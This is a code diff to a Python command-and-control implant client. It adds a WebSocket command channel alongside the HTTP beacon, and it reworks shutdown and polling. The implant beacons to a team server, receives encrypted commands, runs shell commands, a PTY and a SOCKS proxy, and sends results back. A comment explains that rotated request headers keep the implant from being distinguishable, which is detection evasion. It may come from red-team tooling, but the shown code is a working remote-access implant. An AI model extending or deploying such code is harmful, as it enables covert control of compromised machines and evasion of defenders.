@@ -12,6 +12,12 @@ from c2.client.beacon import jittered_sleep
 from c2.client.commands import run_shell_command, change_directory
 from c2.client.pty_shell import PTYSession
 from c2.transport.mtls import client_session_from_config
+from c2.transport.selection import (
+    TRANSPORT_WEBSOCKET,
+    transport_type,
+    websocket_port,
+    websocket_url,
+)
 from config import Config, ensure_config, get_port
 from config.profile_handler import (
     build_request_headers,
@@ -23,6 +29,11 @@ from config.profile_handler import (
 # Module-level SOCKS proxy instance (shared across beacon iterations)
 _socks_proxy = None
 
+# Module-level WebSocket client, set when `transport.type` selects it. It lives
+# beside _socks_proxy so the single atexit hook can close it: the pinned rule is
+# that every exit path shares one cleanup implementation.
+_websocket_client = None
+
 
 def _shutdown_resources(pty_session) -> None:
     """Release everything the implant may have started.
@@ -30,15 +41,24 @@ def _shutdown_resources(pty_session) -> None:
     Called from `client kill`, from a SIGTERM, and from Ctrl-C. Keeping one
     implementation means the three paths cannot drift: an earlier version closed
     the PTY only on `client kill`, so SIGTERM (what systemd and docker send)
-    orphaned the forked shell and left the SOCKS listener running.
+    orphaned the forked shell and left the SOCKS listener running. The WebSocket
+    connection joins them here for the same reason — a half-open socket to the
+    team server outlives the process that owned it.
     """
-    global _socks_proxy
+    global _socks_proxy, _websocket_client
 
     if pty_session is not None:
         try:
             pty_session.close()
         except (OSError, ValueError):
             pass
+
+    if _websocket_client is not None:
+        try:
+            _websocket_client.close()
+        except Exception:
+            pass
+        _websocket_client = None
 
     if _socks_proxy is not None:
         try:
@@ -76,6 +96,38 @@ def get_client_identifier():
         return getenv("USER", "") + "@" + uname().nodename + "@" + str(_time())
     else:
         return "unknown@unknown@" + str(_time())
+
+
+def _build_websocket_client(cfg: Config, server_host: str, client_id: str, parsed_profile):
+    """Construct the WebSocket command channel from the config.
+
+    Imported here rather than at module scope so an HTTP-only implant never
+    needs the optional `websockets` package installed.
+    """
+    global _websocket_client
+
+    from c2.transport.mtls import client_ssl_context_from_config
+    from c2.transport.websocket import WebSocketClient
+
+    ssl_context, pin = client_ssl_context_from_config(cfg)
+    url = websocket_url(
+        cfg, server_host, websocket_port(cfg), secure=ssl_context is not None
+    )
+    # The same rotated headers the HTTP beacon sends: a WebSocket handshake is
+    # an HTTP request, and an implant that suddenly presents a default
+    # `Python/3.x websockets` User-Agent is trivially distinguishable.
+    headers = build_request_headers(parsed_profile, "request", cfg)
+    client = WebSocketClient(
+        url,
+        cfg.encryption.key,
+        client_id,
+        ssl_context=ssl_context,
+        pinned_fingerprint=pin,
+        headers=headers,
+        reconnect_delay=max(1.0, float(cfg.beacon.sleep_seconds)),
+    )
+    _websocket_client = client
+    return client
 
 
 def run_client(
@@ -117,7 +169,15 @@ def run_client(
     # it still sees a PTY created after `client pty start` replaced the object.
     atexit.register(lambda: _shutdown_resources(pty_session))
 
-    print(f"C2 client beaconing to {base_url} every ~{beacon.sleep_seconds}s "
+    # transport.type decides only how a command arrives and how output goes
+    # back; the dispatch chain below never learns which one is in use.
+    transport = transport_type(cfg)
+    ws_client = _build_websocket_client(
+        cfg, server_host, client_id, parsed_profile
+    ) if transport == TRANSPORT_WEBSOCKET else None
+
+    channel = f"websocket {ws_client.url}" if ws_client else base_url
+    print(f"C2 client beaconing to {channel} every ~{beacon.sleep_seconds}s "
           f"(id {client_id}). Press Ctrl-C to stop.", flush=True)
     connected = False
     warned_unreachable = False
@@ -132,6 +192,15 @@ def run_client(
         return build_uri(parsed_profile, request_type, append, cfg)
 
     def post_output(message: str, request_type: str = "response"):
+        if ws_client is not None:
+            # Results travel on the socket that delivered the command. On a
+            # dropped connection the result is lost exactly as the HTTP path
+            # loses one when its POST raises, and the implant reconnects on the
+            # next poll — mixing transports here would let a broken WebSocket
+            # path hide behind a working HTTP one.
+            if not ws_client.post_output(message, request_type):
+                print("websocket closed before the result could be sent", flush=True)
+            return
         try:
             encrypted = cipher.encrypt(message.encode())
             uri = get_uri(request_type)
@@ -157,11 +226,17 @@ def run_client(
             return None
         return " ".join(parts[2:]).replace("\\", "/")
 
-    while True:
-        # GET command from server with rotated headers
+    def poll_http() -> str | None:
+        """One HTTP beacon: the decrypted command, or None.
+
+        None means "nothing to do this cycle" — delivered, unreachable, refused
+        or undecryptable alike — and the caller applies the jittered sleep. The
+        warning flags stay here so HTTP keeps the diagnostics it always had.
+        """
+        nonlocal connected, warned_unreachable, warned_bad_key
+
         cmd_uri = get_uri("request", append=encrypted_client)
         cmd_headers = build_headers("request")
-
         try:
             resp = session.get(
                 url=f"{base_url}{cmd_uri}",
@@ -180,20 +255,31 @@ def run_client(
                     flush=True,
                 )
             if resp.status_code == 404:
-                jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
-                continue
+                return None
         except RequestException as exc:
             if not warned_unreachable:
                 warned_unreachable = True
                 print(f"cannot reach {base_url} yet ({exc.__class__.__name__}); still retrying.", flush=True)
-            jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
-            continue
+            return None
 
         try:
-            command = cipher.decrypt(resp.content).decode()
+            return cipher.decrypt(resp.content).decode()
         except Exception:
-            jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
-            continue
+            return None
+
+    while True:
+        if ws_client is not None:
+            # The socket blocks for command_timeout internally, so a None result
+            # is already rate-limited; adding the beacon sleep on top would
+            # throw away the latency a persistent connection buys.
+            command = ws_client.next_command()
+            if command is None:
+                continue
+        else:
+            command = poll_http()
+            if command is None:
+                jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
+                continue
 
         # --- Command dispatch ---
         if command.startswith("cd "):
@@ -366,8 +452,10 @@ def run_client(
             _handle_module_cmd("activity_report", command[len("client report"):], post_output)
 
         elif command.startswith("client kill"):
-            _shutdown_resources(pty_session)
+            # Acknowledge before tearing the socket down: _shutdown_resources
+            # closes the WebSocket, and a result posted afterwards is lost.
             post_output(f"{client_id} has been killed.\n")
+            _shutdown_resources(pty_session)
             sys.exit()
 
         elif command.startswith("client sleep "):
@@ -389,7 +477,10 @@ def run_client(
         else:
             post_output(f"Unknown client command: {command}\n")
 
-        jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
+        if ws_client is None:
+            # HTTP's poll pacing. The socket blocks for command_timeout instead,
+            # so this would only add dead time to a persistent connection.
+            jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
 
 
 def _handle_socks_proxy(command, post_output):
